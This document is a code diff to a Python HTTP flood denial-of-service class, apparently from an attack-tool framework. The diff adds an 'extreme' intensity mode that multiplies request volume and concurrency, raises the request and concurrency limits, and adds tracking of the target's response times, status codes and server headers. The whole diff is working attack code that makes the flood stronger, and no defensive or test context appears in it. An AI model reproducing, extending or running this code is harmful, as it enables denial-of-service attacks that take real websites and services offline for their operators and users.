@@ -34,25 +34,38 @@ class HTTPFloodAttack(BaseAttack):
     
     def get_parameters(self) -> Dict[str, Any]:
         return {
+            'attack_intensity': {
+                'type': 'select',
+                'default': 'medium',
+                'options': ['low', 'medium', 'high', 'extreme'],
+                'description': 'Attack intensity level (affects request count and concurrency)'
+            },
+            'duration': {
+                'type': 'int',
+                'default': 60,
+                'min': 10,
+                'max': 3600,
+                'description': 'Attack duration in seconds (0 = until manual stop)'
+            },
             'request_count': {
                 'type': 'int',
                 'default': 1000,
                 'min': 100,
-                'max': 10000,
+                'max': 50000,
                 'description': 'Number of requests to send'
             },
             'concurrent_requests': {
                 'type': 'int',
                 'default': 50,
                 'min': 10,
-                'max': 200,
+                'max': 500,
                 'description': 'Number of concurrent requests'
             },
             'request_delay': {
                 'type': 'float',
                 'default': 0.01,
                 'min': 0.001,
-                'max': 1.0,
+                'max': 5.0,
                 'description': 'Delay between requests (seconds)'
             },
             'method': {
@@ -70,15 +83,39 @@ class HTTPFloodAttack(BaseAttack):
             }
         }
     
+    def _apply_intensity_settings(self, intensity: str, base_count: int, base_concurrent: int, base_delay: float):
+        """Apply intensity multipliers to attack parameters"""
+        intensity_settings = {
+            'low': {'count_multiplier': 0.5, 'concurrent_multiplier': 0.5, 'delay_multiplier': 2.0},
+            'medium': {'count_multiplier': 1.0, 'concurrent_multiplier': 1.0, 'delay_multiplier': 1.0},
+            'high': {'count_multiplier': 2.0, 'concurrent_multiplier': 2.0, 'delay_multiplier': 0.5},
+            'extreme': {'count_multiplier': 5.0, 'concurrent_multiplier': 3.0, 'delay_multiplier': 0.1}
+        }
+        
+        settings = intensity_settings.get(intensity, intensity_settings['medium'])
+        
+        adjusted_count = int(base_count * settings['count_multiplier'])
+        adjusted_concurrent = int(base_concurrent * settings['concurrent_multiplier'])
+        adjusted_delay = base_delay * settings['delay_multiplier']
+        
+        return adjusted_count, adjusted_concurrent, adjusted_delay
+    
     def _execute_attack(self) -> None:
         """Execute HTTP flood attack"""
         try:
-            # Get parameters
-            request_count = self.params.get('request_count', 1000)
-            concurrent_requests = self.params.get('concurrent_requests', 50)
-            request_delay = self.params.get('request_delay', 0.01)
+            # Apply intensity settings
+            intensity = self.params.get('attack_intensity', 'medium')
+            request_count, concurrent_requests, request_delay = self._apply_intensity_settings(
+                intensity,
+                self.params.get('request_count', 1000),
+                self.params.get('concurrent_requests', 50),
+                self.params.get('request_delay', 0.01)
+            )
+            
+            # Get other parameters
             method = self.params.get('method', 'GET')
             payload_size = self.params.get('payload_size', 1024)
+            duration = self.params.get('duration', 0)
             
             # Create async event loop
             loop = asyncio.new_event_loop()
@@ -177,26 +214,55 @@ class HTTPFloodAttack(BaseAttack):
                     async with self.session.head(url, headers=headers) as response:
                         await self._handle_response(response, start_time)
                 
-                # Update statistics
-                self._update_stats(packets=1, bytes=len(str(headers)) + (len(data) if data else 0))
+                # Update detailed statistics
+                request_size = len(str(headers)) + (len(data) if data else 0)
+                self._update_stats(packets=1, bytes=request_size)
+                self.stats['requests_sent'] += 1
                 
             except Exception as e:
                 self._add_error(f"Request error: {str(e)}")
     
     async def _handle_response(self, response, start_time: float):
-        """Handle HTTP response"""
+        """Handle HTTP response with detailed statistics"""
         try:
             response_time = (time.time() - start_time) * 1000  # Convert to milliseconds
+            
+            # Record response time
+            self.stats['response_times'].append(response_time)
+            
+            # Track status codes
+            status_code = str(response.status)
+            if status_code in self.stats['status_codes']:
+                self.stats['status_codes'][status_code] += 1
+            else:
+                self.stats['status_codes'][status_code] = 1
             
             # Log response details
             if response.status < 400:
                 # Successful response
-                pass
+                self.stats['successful_requests'] += 1
+                
+                # Store response info for debugging
+                response_info = {
+                    'status': response.status,
+                    'response_time': response_time,
+                    'content_length': response.headers.get('content-length', 'unknown'),
+                    'server': response.headers.get('server', 'unknown'),
+                    'timestamp': time.time()
+                }
+                
+                # Keep only last 100 responses to avoid memory issues
+                if len(self.stats['target_responses']) >= 100:
+                    self.stats['target_responses'].pop(0)
+                self.stats['target_responses'].append(response_info)
+                
             else:
                 # Error response
-                self._add_error(f"HTTP {response.status}: {response.reason}")
+                self.stats['failed_requests'] += 1
+                self._add_error(f"HTTP {response.status}: {response.reason} (Response time: {response_time:.2f}ms)")
                 
         except Exception as e:
+            self.stats['failed_requests'] += 1
             self._add_error(f"Response handling error: {str(e)}")
     
     def _generate_payload(self, size: int) -> str:
